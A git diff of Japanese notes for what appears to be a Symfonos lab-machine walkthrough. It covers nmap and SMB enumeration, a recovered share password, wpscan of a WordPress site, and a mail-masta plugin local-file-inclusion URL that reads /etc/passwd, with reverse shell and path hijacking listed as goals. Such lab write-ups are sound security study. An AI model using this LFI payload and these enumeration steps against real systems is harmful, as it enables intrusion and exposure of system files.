@@ -1,3 +1,7 @@
+## 前提
+### 事前知識
+  - [SMTPとPOP,IMAP](https://www.youtube.com/watch?v=1WwvIgqDMYI&t=1s)
+  - [smb](https://www.youtube.com/watch?v=7tJ95hTGfwg)
 ### 論点
 - SMTPでosコマンドインジェクション(reverse-shell)
 - パスハイジャック
@@ -6,15 +10,19 @@
 ### 参考
 - smtp マスタリングTCP/IP cf309
 ## 攻略
-- enum4linux
-  - enum4linux $IP
-  - helios,anonyumous
+
 - nmap
   - 22,25,80
   - 139,445はsamba
+  - domain nameが`symfonos.local`だとわかる
   - smtp(25)があるので、メールサービスがあるかもしれない
   - `sudo nmap --script vuln -p22,25,80,139,445 $IP | tee nmap-script.log`
     - smtp(25),smb(445)に脆弱性があることがわかる
+- smbを調べる
+  - enum4linuxはsmbプロトコルを調べるコマンド
+  - `enum4linux $IP`または`enum4linux symfonos.local`でもいい
+  - helios,anonyumous
+- ドメインネームを設定する `192.168.56.161 symfonos.local`
 - webサイト(80)を見る
   - サイトやhtmlソースには何もなし
 - smb
@@ -23,12 +31,14 @@
   - `smbclient //$IP/anonymous`
   - helpでわからないコマンドは探す
   - `get attention.txt`
+  - 取得したファイルを見るとパスワードがある
   - `quit`
   - `smbclient //$IP/helios -U helios`
+  - パスワードは`qwerty`
   - `get research.txt`
   - `get todo.txt`
 - `/h3l105`というパスが見つかるので、見るとサイトが読みにくいので、ソースを見てドメインネームを設定する。wordpressであることがわかる
-- ドメインネームを設定する `192.168.56.161 symfonos.local`
+
 - `wpscan --url http://symfonos.local/h3l105/ -e ap`
   - mail-mastaというpluginが見つかる。これには脆弱性があるexploitdbで探索するとLFIができることがわかる
   - `http://server/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd`これをメモに貼っておく
